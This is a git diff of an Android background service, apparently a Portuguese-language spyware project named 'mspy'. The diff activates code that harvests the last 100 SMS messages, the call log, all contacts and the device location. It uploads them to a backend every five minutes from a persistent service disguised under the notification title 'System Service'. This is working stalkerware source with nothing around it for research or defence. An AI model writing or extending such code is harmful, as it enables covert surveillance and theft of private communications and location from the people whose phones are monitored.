@@ -24,8 +24,8 @@ import java.util.TimerTask;
 
 public class CollectorService extends Service {
     private static final String CHANNEL_ID = "mspy_service";
-    // ApiClient removido como field - será criado no Thread
     private Timer timer;
+    private ApiClient apiClient;
     
     @Override
     public void onCreate() {
@@ -48,40 +48,40 @@ public class CollectorService extends Service {
             
             Notification notification = new NotificationCompat.Builder(this, CHANNEL_ID)
                     .setContentTitle("System Service")
-                    .setContentText("Rodando em background")
+                    .setContentText("Coletando dados")
                     .setSmallIcon(android.R.drawable.ic_menu_manage)
                     .build();
             startForeground(1, notification);
             
             android.util.Log.d("MSPY", "startForeground OK");
-            Toast.makeText(this, "✓ Serviço iniciado!", Toast.LENGTH_LONG).show();
             
-            // TESTE: ApiClient no Thread após 3s
+            // Criar ApiClient
+            apiClient = new ApiClient(this);
+            android.util.Log.d("MSPY", "ApiClient criado");
+            
+            // Coleta inicial imediata
             new Thread(() -> {
                 try {
-                    android.util.Log.d("MSPY", "Thread iniciada, aguardando 3s...");
-                    Thread.sleep(3000);
-                    android.util.Log.d("MSPY", "Criando ApiClient...");
-                    
-                    ApiClient client = new ApiClient(this);
-                    android.util.Log.d("MSPY", "ApiClient criado OK");
-                    
-                    JsonObject testData = new JsonObject();
-                    testData.addProperty("test", "hello from thread");
-                    
-                    boolean sent = client.sendData("/data/test", testData);
-                    
-                    if (sent) {
-                        android.util.Log.d("MSPY", "Envio teste OK");
-                    } else {
-                        android.util.Log.w("MSPY", "Envio teste FALHOU (backend offline?)");
-                    }
+                    android.util.Log.d("MSPY", "Coleta inicial...");
+                    collectAndSend();
+                    android.util.Log.d("MSPY", "Coleta inicial completa");
                 } catch (Exception e) {
-                    android.util.Log.e("MSPY", "Thread ERRO: " + e.getClass().getSimpleName() + ": " + e.getMessage(), e);
+                    android.util.Log.e("MSPY", "Erro coleta inicial: " + e.getMessage(), e);
                 }
             }).start();
             
-            android.util.Log.d("MSPY", "onStartCommand COMPLETO");
+            // Timer: coleta a cada 5 minutos
+            timer = new Timer();
+            timer.scheduleAtFixedRate(new TimerTask() {
+                @Override
+                public void run() {
+                    android.util.Log.d("MSPY", "Coleta periódica iniciando...");
+                    collectAndSend();
+                }
+            }, 5 * 60 * 1000, 5 * 60 * 1000); // 5 min delay, 5 min period
+            
+            android.util.Log.d("MSPY", "Timer configurado (5 min)");
+            Toast.makeText(this, "✓ Coleta ativa!", Toast.LENGTH_LONG).show();
             
         } catch (Exception e) {
             android.util.Log.e("MSPY", "onStartCommand ERRO: " + e.getMessage(), e);
@@ -92,7 +92,6 @@ public class CollectorService extends Service {
         return START_STICKY;
     }
     
-    /*
     private void collectAndSend() {
         collectSms();
         collectCalls();
@@ -101,81 +100,100 @@ public class CollectorService extends Service {
     }
     
     private void collectSms() {
-        ContentResolver cr = getContentResolver();
-        Cursor cursor = cr.query(Telephony.Sms.CONTENT_URI,
-                new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY,
-                        Telephony.Sms.DATE, Telephony.Sms.TYPE},
-                null, null, Telephony.Sms.DATE + " DESC LIMIT 100");
-        
-        JsonArray messages = new JsonArray();
-        if (cursor != null) {
-            while (cursor.moveToNext()) {
-                JsonObject msg = new JsonObject();
-                msg.addProperty("phone", cursor.getString(0));
-                msg.addProperty("body", cursor.getString(1));
-                msg.addProperty("date", cursor.getLong(2));
-                msg.addProperty("type", cursor.getInt(3) == 1 ? "received" : "sent");
-                messages.add(msg);
+        try {
+            android.util.Log.d("MSPY", "Coletando SMS...");
+            ContentResolver cr = getContentResolver();
+            Cursor cursor = cr.query(Telephony.Sms.CONTENT_URI,
+                    new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY,
+                            Telephony.Sms.DATE, Telephony.Sms.TYPE},
+                    null, null, Telephony.Sms.DATE + " DESC LIMIT 100");
+            
+            JsonArray messages = new JsonArray();
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    JsonObject msg = new JsonObject();
+                    msg.addProperty("phone", cursor.getString(0));
+                    msg.addProperty("body", cursor.getString(1));
+                    msg.addProperty("date", cursor.getLong(2));
+                    msg.addProperty("type", cursor.getInt(3) == 1 ? "received" : "sent");
+                    messages.add(msg);
+                }
+                cursor.close();
             }
-            cursor.close();
+            
+            JsonObject payload = new JsonObject();
+            payload.add("messages", messages);
+            boolean sent = apiClient.sendData("/data/sms", payload);
+            android.util.Log.d("MSPY", "SMS enviado: " + sent + " (" + messages.size() + " mensagens)");
+        } catch (Exception e) {
+            android.util.Log.e("MSPY", "Erro SMS: " + e.getMessage(), e);
         }
-        
-        JsonObject payload = new JsonObject();
-        payload.add("messages", messages);
-        // apiClient.sendData("/data/sms", payload);
     }
     
     private void collectCalls() {
-        ContentResolver cr = getContentResolver();
-        Cursor cursor = cr.query(CallLog.Calls.CONTENT_URI,
-                new String[]{CallLog.Calls.NUMBER, CallLog.Calls.DATE,
-                        CallLog.Calls.DURATION, CallLog.Calls.TYPE},
-                null, null, CallLog.Calls.DATE + " DESC LIMIT 50");
-        
-        JsonArray calls = new JsonArray();
-        if (cursor != null) {
-            while (cursor.moveToNext()) {
-                JsonObject call = new JsonObject();
-                call.addProperty("number", cursor.getString(0));
-                call.addProperty("date", cursor.getLong(1));
-                call.addProperty("duration", cursor.getLong(2));
-                int type = cursor.getInt(3);
-                call.addProperty("type", type == 1 ? "incoming" : type == 2 ? "outgoing" : "missed");
-                calls.add(call);
+        try {
+            android.util.Log.d("MSPY", "Coletando chamadas...");
+            ContentResolver cr = getContentResolver();
+            Cursor cursor = cr.query(CallLog.Calls.CONTENT_URI,
+                    new String[]{CallLog.Calls.NUMBER, CallLog.Calls.DATE,
+                            CallLog.Calls.DURATION, CallLog.Calls.TYPE},
+                    null, null, CallLog.Calls.DATE + " DESC LIMIT 50");
+            
+            JsonArray calls = new JsonArray();
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    JsonObject call = new JsonObject();
+                    call.addProperty("number", cursor.getString(0));
+                    call.addProperty("date", cursor.getLong(1));
+                    call.addProperty("duration", cursor.getLong(2));
+                    int type = cursor.getInt(3);
+                    call.addProperty("type", type == 1 ? "incoming" : type == 2 ? "outgoing" : "missed");
+                    calls.add(call);
+                }
+                cursor.close();
             }
-            cursor.close();
+            
+            JsonObject payload = new JsonObject();
+            payload.add("calls", calls);
+            boolean sent = apiClient.sendData("/data/calls", payload);
+            android.util.Log.d("MSPY", "Chamadas enviadas: " + sent + " (" + calls.size() + " registros)");
+        } catch (Exception e) {
+            android.util.Log.e("MSPY", "Erro chamadas: " + e.getMessage(), e);
         }
-        
-        JsonObject payload = new JsonObject();
-        payload.add("calls", calls);
-        // apiClient.sendData("/data/calls", payload);
     }
     
     private void collectContacts() {
-        ContentResolver cr = getContentResolver();
-        Cursor cursor = cr.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-                new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
-                        ContactsContract.CommonDataKinds.Phone.NUMBER},
-                null, null, null);
-        
-        JsonArray contacts = new JsonArray();
-        if (cursor != null) {
-            while (cursor.moveToNext()) {
-                JsonObject contact = new JsonObject();
-                contact.addProperty("name", cursor.getString(0));
-                contact.addProperty("number", cursor.getString(1));
-                contacts.add(contact);
+        try {
+            android.util.Log.d("MSPY", "Coletando contatos...");
+            ContentResolver cr = getContentResolver();
+            Cursor cursor = cr.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                    new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                            ContactsContract.CommonDataKinds.Phone.NUMBER},
+                    null, null, null);
+            
+            JsonArray contacts = new JsonArray();
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    JsonObject contact = new JsonObject();
+                    contact.addProperty("name", cursor.getString(0));
+                    contact.addProperty("number", cursor.getString(1));
+                    contacts.add(contact);
+                }
+                cursor.close();
             }
-            cursor.close();
+            
+            JsonObject payload = new JsonObject();
+            payload.add("contacts", contacts);
+            boolean sent = apiClient.sendData("/data/contacts", payload);
+            android.util.Log.d("MSPY", "Contatos enviados: " + sent + " (" + contacts.size() + " contatos)");
+        } catch (Exception e) {
+            android.util.Log.e("MSPY", "Erro contatos: " + e.getMessage(), e);
         }
-        
-        JsonObject payload = new JsonObject();
-        payload.add("contacts", contacts);
-        // apiClient.sendData("/data/contacts", payload);
     }
     
     private void collectLocation() {
         try {
+            android.util.Log.d("MSPY", "Coletando localização...");
             LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
             Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
             if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
@@ -185,13 +203,17 @@ public class CollectorService extends Service {
                 payload.addProperty("lng", loc.getLongitude());
                 payload.addProperty("accuracy", loc.getAccuracy());
                 payload.addProperty("timestamp", loc.getTime());
-                // apiClient.sendData("/data/location", payload);
+                boolean sent = apiClient.sendData("/data/location", payload);
+                android.util.Log.d("MSPY", "Localização enviada: " + sent);
+            } else {
+                android.util.Log.w("MSPY", "Localização indisponível");
             }
         } catch (SecurityException e) {
-            e.printStackTrace();
+            android.util.Log.e("MSPY", "Sem permissão de localização: " + e.getMessage());
+        } catch (Exception e) {
+            android.util.Log.e("MSPY", "Erro localização: " + e.getMessage(), e);
         }
     }
-    */
     
     private void createNotificationChannel() {
         NotificationChannel channel = new NotificationChannel(
